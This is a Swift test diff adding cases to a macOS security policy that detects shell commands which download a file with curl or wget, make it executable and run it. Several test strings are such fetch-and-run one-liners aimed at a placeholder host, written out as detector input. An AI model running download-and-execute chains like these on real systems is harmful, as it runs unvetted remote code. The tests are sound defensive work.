@@ -314,3 +314,40 @@ final class LOLBinExecutionPolicyTests: XCTestCase {
     }
 
 }
+
+extension LOLBinExecutionPolicyTests {
+    func testDownloadExecutionUsesOnlyOneShellProgramAndOneLiteralOutput() throws {
+        for command in [
+            "curl -fsSL https://example.invalid/tool?token=secret -o /tmp/tool && chmod +x /tmp/tool && /tmp/tool",
+            "/usr/bin/curl -o ./tool https://example.invalid/a; /bin/chmod 755 ./tool; exec ./tool",
+            #"wget -qO "/tmp/tool" https://example.invalid/a && chmod u+x "/tmp/tool" && "/tmp/tool""#
+        ] {
+            let finding = try XCTUnwrap(LOLBinExecutionPolicy.finding(
+                executablePath: "/bin/zsh", arguments: ["zsh", "-lc", command]
+            ))
+            XCTAssertEqual(finding.reason, "download_chmod_execute")
+            XCTAssertEqual(finding.tier, .protected)
+            XCTAssertNil(finding.matchedCommand)
+        }
+    }
+
+    func testOrdinaryCommandsAndUnrelatedOperandsDoNotFormDownloadChain() {
+        let download = "curl -o /tmp/tool https://example.invalid/a"
+        for args in [
+            ["sh", "-c", download + "; chmod +x /tmp/tool; /tmp/other"],
+            ["sh", "-c", download + "; chmod +x /tmp/other; /tmp/tool"],
+            ["sh", "-c", download + "; chmod 644 /tmp/tool; /tmp/tool"],
+            ["sh", "-c", download + "; chmod +x /tmp/tool; codesign -v /tmp/tool"],
+            ["sh", "-c", download + "; chmod +x /tmp/tool; echo /tmp/tool"],
+            ["sh", "-c", "echo 'curl -o /tmp/tool https://example.invalid/a; chmod +x /tmp/tool; /tmp/tool'"],
+            ["sh", "-c", download, "; chmod +x /tmp/tool; /tmp/tool"],
+            ["sh", "-c", "make install; chmod +x ./tool; ./tool"],
+            ["sh", "-c", download + "; chmod +x /tmp/tool; ./tool"],
+            ["sh", "-c", download + "; chmod +x /tmp/tool; /tmp/Tool"]
+        ] {
+            XCTAssertNotEqual(LOLBinExecutionPolicy.finding(
+                executablePath: "/bin/sh", arguments: args
+            )?.reason, "download_chmod_execute")
+        }
+    }
+}
